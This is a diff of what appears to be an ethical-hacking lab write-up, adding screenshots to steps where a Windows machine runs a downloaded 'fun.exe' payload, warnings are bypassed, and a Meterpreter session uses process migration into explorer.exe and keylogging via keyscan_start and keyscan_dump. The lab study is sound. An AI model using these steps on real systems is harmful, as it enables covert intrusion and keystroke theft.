@@ -74,21 +74,22 @@ http://192.168.1.2/fun.exe  ( Replace IP address appropriately)
 The file "fun.exe" downloads. 
 ## OUTPUT:
 
-
-
 Bypass any warning boxes, double-click the file, and allow it to run.
 ## OUTPUT:
 
 
+<img width="572" height="102" alt="image" src="https://github.com/user-attachments/assets/afb1b9bd-6780-49a7-9bba-a630dd0eb0b4" />
 
 On kali/parrot give the command exploit
 ## OUTPUT:
 
+<img width="505" height="177" alt="image" src="https://github.com/user-attachments/assets/39de246f-c47d-4d9c-b667-7b022b0b84b6" />
 
 
 To see a list of processes, at the meterpreter > prompt, execute this command:
 ps  ⇒ can see the fun.exe process running with pid 1156
 ## OUTPUT:
+<img width="442" height="420" alt="image" src="https://github.com/user-attachments/assets/840c048a-297c-4ace-be6b-502c359a0930" />
 
 
 
@@ -100,6 +101,7 @@ At the meterpreter > prompt, execute this command:
 migrate -N explorer.exe
 ## OUTPUT:
 
+<img width="515" height="383" alt="image" src="https://github.com/user-attachments/assets/452de20b-7bc7-47e1-8c5d-549b00592625" />
 
 at meterpreter > prompt, execute this command:
 netstat
@@ -108,6 +110,7 @@ Notice the "PID/Program name" value for this connection, which is redacted
 ## OUTPUT:
 
 
+<img width="1687" height="932" alt="image" src="https://github.com/user-attachments/assets/392b66ee-ccd8-4b8c-be8f-abd8e82362f1" />
 
 Post Exploitation
 The target is now owned. Following are meterpreter commands for key capturing in the target machine
@@ -116,9 +119,8 @@ keyscan_start	Begins capturing keys typed in the target. On the Windows target, 
 
 
 
-
+https://github.com/Ashlinsweety/eth-6/blob/main/image-9.png
 keyscan_dump	Shows the keystrokes captured so far
-## OUTPUT:
 
 
 ## RESULT:
